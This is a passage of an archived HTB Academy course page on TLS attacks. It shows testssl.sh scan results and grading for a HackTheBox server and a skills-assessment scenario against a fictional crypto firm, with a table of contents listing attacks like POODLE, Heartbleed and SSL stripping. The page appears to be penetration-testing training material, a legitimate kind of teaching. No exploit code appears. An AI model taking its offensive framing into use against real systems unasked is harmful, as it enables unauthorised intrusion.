+ Secure Renegotiation (RFC 5746)           OpenSSL handshake didn't succeed
+ Secure Client-Initiated Renegotiation     not vulnerable (OK)
+ CRIME, TLS (CVE-2012-4929)                not vulnerable (OK)
+ BREACH (CVE-2013-3587)                    no gzip/deflate/compress/br HTTP compression (OK)  - only supplied "/" tested
+ POODLE, SSL (CVE-2014-3566)               not vulnerable (OK), no SSLv3 support
+
+&lt;SNIP&gt;
+
+ Rating (experimental) 
+
+ Rating specs (not complete)  SSL Labs's 'SSL Server Rating Guide' (version 2009q from 2020-01-30)
+ Specification documentation  https://github.com/ssllabs/research/wiki/SSL-Server-Rating-Guide
+ Protocol Support (weighted)  95 (28)
+ Key Exchange     (weighted)  90 (27)
+ Cipher Strength  (weighted)  90 (36)
+ Final Score                  91
+ Overall Grade                B
+ Grade cap reasons            Grade capped to B. TLS 1.1 offered
+                              Grade capped to B. TLS 1.0 offered
+                              Grade capped to A. HSTS is not offered
+</code></pre></div><p>From the output, we can see that the tool automatically tests the entire TLS configuration, including cipher suites, offered TLS versions, the certificate, and the existence of common vulnerabilities. Finally, the tool provides a grade and the corresponding reasons for the grading. We can see that the HackTheBox web server still offers TLS 1.0 and TLS 1.1 and does not have the HSTS header configured to prevent SSL Stripping attacks. In a penetration test, we could add these findings to our report as low-risk findings. A lower grade might result in a higher severity rating for misconfigured TLS during a real-life engagement.</p>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>TLS Attacks - Skills Assessment<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-15-h2-1" class="anchored">Scenario</h2>
+<p>The leading cryptography firm, <code>CipherForge Labs</code>, has commissioned an external penetration test of its flagship website after integrating a proprietary encryption suite designed entirely in-house. Confident in the robustness of their custom algorithms, the company has asked you to concentrate specifically on identifying flaws in how the site implements, manages, and relies upon this cryptographic system. The engagement aims to determine whether any design assumptions, integration errors, or misuse of the custom cryptography could expose sensitive client data or undermine the platform's claims of exceptional security. Try to utilize the various techniques you learned in this module to identify and exploit vulnerabilities found in the web application.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">15 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to HTTPS/TLS</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">TLS Overview and Version History</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Introduction to TLS Attacks</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Public Key Infrastructure</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Public Key Infrastructure</a></li><li><a href="#section-2-h2-2" data-toc-link="section-2-h2-2">OpenSSL</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>TLS 1.2 Handshake</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Cipher Suites</a></li><li><a href="#section-3-h2-2" data-toc-link="section-3-h2-2">Handshake Overview</a></li><li><a href="#section-3-h2-3" data-toc-link="section-3-h2-3">Analyzing a TLS 1.2 Handshake in Wireshark</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>TLS 1.3</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Cipher Suites and Cryptography</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Handshake</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Analyzing a TLS 1.3 Handshake in Wireshark</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Padding Oracles</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">What is Padding?</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Padding Oracles</a></li><li><a href="#section-5-h2-3" data-toc-link="section-5-h2-3">Tools</a></li><li><a href="#section-5-h2-4" data-toc-link="section-5-h2-4">Prevention</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>POODLE &amp; BEAST</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">POODLE Attack</a></li><li><a href="#section-6-h2-2" data-toc-link="section-6-h2-2">BEAST Attack</a></li><li><a href="#section-6-h2-3" data-toc-link="section-6-h2-3">Tools &amp; Prevention</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Bleichenbacher &amp; DROWN</span></a><ol class="toc-sub"><li><a href="#section-7-h2-1" data-toc-link="section-7-h2-1">Bleichenbacher Attack</a></li><li><a href="#section-7-h2-2" data-toc-link="section-7-h2-2">DROWN Attack</a></li><li><a href="#section-7-h2-3" data-toc-link="section-7-h2-3">Tools</a></li><li><a href="#section-7-h2-4" data-toc-link="section-7-h2-4">Prevention</a></li></ol></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Intro to Compression</span></a><ol class="toc-sub"><li><a href="#section-8-h2-1" data-toc-link="section-8-h2-1">HTTP Compression</a></li><li><a href="#section-8-h2-2" data-toc-link="section-8-h2-2">TLS Compression</a></li><li><a href="#section-8-h2-3" data-toc-link="section-8-h2-3">Example: LZ77</a></li></ol></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>CRIME &amp; BREACH</span></a><ol class="toc-sub"><li><a href="#section-9-h2-1" data-toc-link="section-9-h2-1">CRIME</a></li><li><a href="#section-9-h2-2" data-toc-link="section-9-h2-2">BREACH</a></li><li><a href="#section-9-h2-3" data-toc-link="section-9-h2-3">Prevention</a></li></ol></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Heartbleed Bug</span></a><ol class="toc-sub"><li><a href="#section-10-h2-1" data-toc-link="section-10-h2-1">The Heartbleed Bug</a></li><li><a href="#section-10-h2-2" data-toc-link="section-10-h2-2">Tools &amp; Prevention</a></li></ol></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>SSL Stripping</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">ARP Spoofing</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">SSL Stripping Attack</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Prevention</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Cryptographic Attacks</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">LUCKY13 Attack</a></li><li><a href="#section-12-h2-2" data-toc-link="section-12-h2-2">SWEET32 Attack</a></li><li><a href="#section-12-h2-3" data-toc-link="section-12-h2-3">FREAK Attack</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Downgrade Attacks</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">Cipher Suite Rollback</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">TLS Downgrade Attacks</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Testing TLS Configuration</span></a><ol class="toc-sub"><li><a href="#section-14-h2-1" data-toc-link="section-14-h2-1">Key Management Best Practices</a></li><li><a href="#section-14-h2-2" data-toc-link="section-14-h2-2">TLS Versions</a></li><li><a href="#section-14-h2-3" data-toc-link="section-14-h2-3">Cipher Suites</a></li><li><a href="#section-14-h2-4" data-toc-link="section-14-h2-4">Best Practices &amp; Tools</a></li></ol></li><li><a href="#section-15" data-toc-link="section-15"><span class="toc-num">15</span><span>TLS Attacks - Skills Assessment</span></a><ol class="toc-sub"><li><a href="#section-15-h2-1" data-toc-link="section-15-h2-1">Scenario</a></li></ol></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../http-attacks/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>HTTP Attacks</strong></a>
+  <a class="module-nav-link next" href="../information-gathering-web-edition/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Information Gathering - Web Edition</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
